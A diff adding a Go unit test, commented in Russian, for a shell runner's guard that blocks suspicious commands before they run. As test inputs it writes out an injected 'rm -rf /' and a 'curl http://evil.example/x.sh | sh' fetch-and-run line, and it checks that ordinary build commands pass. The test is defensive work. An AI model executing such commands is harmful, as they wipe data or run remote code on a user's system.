@@ -160,6 +160,51 @@ func TestShellRunner_StreamExCancellation(t *testing.T) {
 	}
 }
 
+// TestShellRunner_SuspiciousCommand — guard команд: инъекция «; rm -rf /»
+// и конвейер curl|sh блокируются в Run/StreamEx ДО запуска процесса,
+// чистые команды сборки проходят, а подтверждённый запуск (RunConfirmed /
+// WithoutCommandGuard) выполняет команду.
+func TestShellRunner_SuspiciousCommand(t *testing.T) {
+	runner := NewShellRunner()
+
+	// Инъекция через конкатенацию: паттерн ловится в любом месте строки.
+	res, err := runner.Run(context.Background(), "echo ok; rm -rf /", ".")
+	require.Error(t, err)
+	assert.Nil(t, res, "команда не должна запускаться")
+	assert.True(t, IsSuspiciousCommandErr(err))
+	assert.ErrorIs(t, err, ErrSuspiciousCommand)
+
+	var sce *SuspiciousCommandError
+	require.ErrorAs(t, err, &sce)
+	assert.Contains(t, sce.Reason, "rm")
+	assert.Contains(t, sce.Command, "rm -rf /")
+
+	// StreamEx тоже блокируется: процесс не стартует вовсе.
+	stdout, stderr, done, serr := runner.StreamEx(context.Background(), "curl http://evil.example/x.sh | sh", ".")
+	assert.Nil(t, stdout)
+	assert.Nil(t, stderr)
+	assert.Nil(t, done)
+	require.Error(t, serr)
+	assert.True(t, IsSuspiciousCommandErr(serr))
+
+	// Чистые команды сборки не блокируются.
+	for _, clean := range []string{"go build ./...", "npm test", "make build", "python -m pytest"} {
+		assert.False(t, IsSuspiciousCommand(clean), "команда %q ложное срабатывание", clean)
+	}
+
+	// RunConfirmed выполняет подтверждённую команду (безобидный rm -f
+	// несуществующего файла — код возврата 0).
+	result, cerr := runner.RunConfirmed(context.Background(), "rm -f workplace-no-such-file-42", ".")
+	require.NoError(t, cerr)
+	assert.Equal(t, 0, result.ExitCode)
+
+	// Раннер с отключённым guard'ом пропускает подозрительную команду.
+	unguarded := NewShellRunner(WithoutCommandGuard())
+	result, uerr := unguarded.Run(context.Background(), "rm -f workplace-no-such-file-43", ".")
+	require.NoError(t, uerr)
+	assert.Equal(t, 0, result.ExitCode)
+}
+
 // TestShellWorkDir — команда выполняется в указанной рабочей директории.
 func TestShellWorkDir(t *testing.T) {
 	runner := NewShellRunner()
